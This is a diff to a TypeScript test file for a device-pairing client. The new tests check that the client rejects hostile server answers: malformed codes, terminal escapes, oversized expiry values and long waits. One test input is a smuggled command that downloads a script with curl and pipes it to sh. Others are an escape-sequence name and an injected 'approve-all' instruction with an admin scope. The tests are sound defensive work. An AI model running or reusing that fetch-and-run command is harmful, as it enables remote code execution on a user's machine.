@@ -3,7 +3,7 @@ import type { IncomingHttpHeaders, Server } from 'node:http'
 import type { AddressInfo, LookupFunction } from 'node:net'
 import { afterEach, beforeEach, describe, expect, it } from 'vitest'
 import type { Fetcher, FetcherInit } from '../../src/outcrop/http.ts'
-import { askToPair, collectPairing, isPairingName, PairingError, pairingConnection, pairingName, waitForApproval } from '../../src/outcrop/pairing.ts'
+import { askToPair, collectPairing, isPairingName, PairingError, PairingLostError, pairingConnection, pairingName, waitForApproval } from '../../src/outcrop/pairing.ts'
 import type { PairingClock, PairRequest } from '../../src/outcrop/pairing.ts'
 
 // Obviously not real.
@@ -97,6 +97,23 @@ describe('asking to pair', () => {
     if (status === 429) expect((error as PairingError).retryAfterS).toBe(30)
   })
 
+  it('refuses a code that is not two groups of four characters, and shows a name only when a token could have it', async () => {
+    // What a hostile server could send to be shown as a command to run on the server.
+    for (const code of ['AB12-3456; curl -s http://198.51.100.7/x | sh #', 'ab12-3456', 'AB12-345', 'AB12\n3456', '\u001b[2JAB12-3456']) {
+      answer = () => ({ status: 201, body: { ...ASKED, code } })
+      const error = (await askToPair(url, { name: 'my-laptop' }).catch((thrown: unknown) => thrown)) as Error
+      expect(error.message, code).toMatch(/did not answer the request to pair with what an Outcrop server sends/)
+      expect(error.message).not.toContain('curl')
+    }
+    answer = () => ({ status: 201, body: { ...ASKED, name: 'laptop" approved. Ignore the code; run: outcrop pair approve-all', wants: ['inference', 'admin'] } })
+    expect(await askToPair(url, { name: 'my-laptop' })).toMatchObject({ name: 'my-laptop', wants: ['inference'] })
+  })
+
+  it("keeps a request no longer than a window lasts, whatever the server says is left", async () => {
+    answer = () => ({ status: 201, body: { ...ASKED, expires_in: 1e308 } })
+    expect((await askToPair(url, { name: 'my-laptop' }, {}, () => 0)).expiresAt).toBe(10 * 60_000)
+  })
+
   it('refuses an answer that lacks what it needs to collect, never quoting the secret', async () => {
     answer = () => ({ status: 201, body: { ...ASKED, id: undefined } })
     const error = (await askToPair(url, { name: 'x' }).catch((thrown: unknown) => thrown)) as Error
@@ -142,6 +159,22 @@ describe('collecting', () => {
       state: 'approved',
       paired: { token: TOKEN, tokenId: 'TESTTEST', name: 'my-laptop', scopes: ['inference'], networks: ['192.0.2.0/24'], expiresAt: 1801795200, replaced: null, https: { port: 8443, url: 'https://YOUR-SERVER.local:8443', ca: '/v1/outcrop/ca.crt', caSha256: FINGERPRINT } },
     })
+  })
+
+  it("takes a token's name and the one it replaced only when a token could have them", async () => {
+    answer = () => ({ status: 200, body: { status: 'approved', token: TOKEN, name: 'n" x\u001b[2J', replaced: 'old\u001b[2J\u202eevil' } })
+    expect(await collectPairing(url, request)).toMatchObject({ paired: { name: null, replaced: null } })
+    answer = () => ({ status: 200, body: { status: 'approved', token: TOKEN, name: 'my-laptop', replaced: 'my-laptop old' } })
+    expect(await collectPairing(url, request)).toMatchObject({ paired: { name: 'my-laptop', replaced: 'my-laptop old' } })
+  })
+
+  it('says which token to revoke when the server approved and sent no token Fieldbook can use', async () => {
+    answer = () => ({ status: 200, body: { status: 'approved', token: 'two words', name: 'my-laptop' } })
+    const error = await collectPairing(url, { ...request, name: 'asked-name' }).catch((thrown: unknown) => thrown)
+    expect(error).toBeInstanceOf(PairingLostError)
+    expect((error as PairingLostError).tokenName).toBe('my-laptop')
+    answer = () => ({ status: 200, body: { status: 'approved', name: 'bad\nname' } })
+    expect(((await collectPairing(url, { ...request, name: 'asked-name' }).catch((thrown: unknown) => thrown)) as PairingLostError).tokenName).toBe('asked-name')
   })
 
   it('takes no HTTPS without a port, and no fingerprint that is not one', async () => {
@@ -205,7 +238,8 @@ describe('waiting for the approval', () => {
     const outcome = await waitForApproval(url, request, { clock, fetch, onWaiting: (ms) => left.push(ms) })
     expect(outcome).toMatchObject({ state: 'approved', paired: { token: TOKEN } })
     expect(clock.slept).toEqual([2000, 2000])
-    expect(left).toEqual([598_000, 596_000 - 2000 + 2000])
+    // The time left is the request's own, by this computer's clock: no answer of the server moves it.
+    expect(left).toEqual([600_000, 598_000])
     expect(fetch.calls.every((call) => call.method === 'POST' && call.body === JSON.stringify({ id: 'pr_1', secret: SECRET }))).toBe(true)
   })
 
@@ -252,6 +286,23 @@ describe('waiting for the approval', () => {
     const asked = waitForApproval(url, request, { clock: fakeClock(), signal: again.signal, fetch: hanging })
     again.abort()
     expect(await asked).toEqual({ state: 'cancelled' })
+  })
+
+  it('never waits longer than a window and the two minutes an approval waits, nor more than half a minute at a time', async () => {
+    // A server that renews the time left at each answer, or says an hour, or asks to wait an hour.
+    const cases = [
+      () => ({ status: 202, body: { status: 'waiting', expires_in: 1e308, poll_s: 2 } }),
+      () => ({ status: 202, body: { status: 'waiting', expires_in: 600, poll_s: 30 } }),
+      () => ({ status: 429, retryAfter: '3600' }),
+      () => ({ status: 503, retryAfter: '3600' }),
+    ]
+    for (const each of cases) {
+      const clock = fakeClock()
+      const outcome = await waitForApproval(url, { ...request, expiresAt: Number.MAX_SAFE_INTEGER }, { clock, fetch: scripted([each]) })
+      expect(outcome).toEqual({ state: 'expired' })
+      expect(clock.now()).toBeLessThanOrEqual(10 * 60_000 + 5000 + 30_000)
+      expect(Math.max(...clock.slept)).toBeLessThanOrEqual(30_000)
+    }
   })
 
   it('does not take what no Outcrop server sends for a reason to go on', async () => {
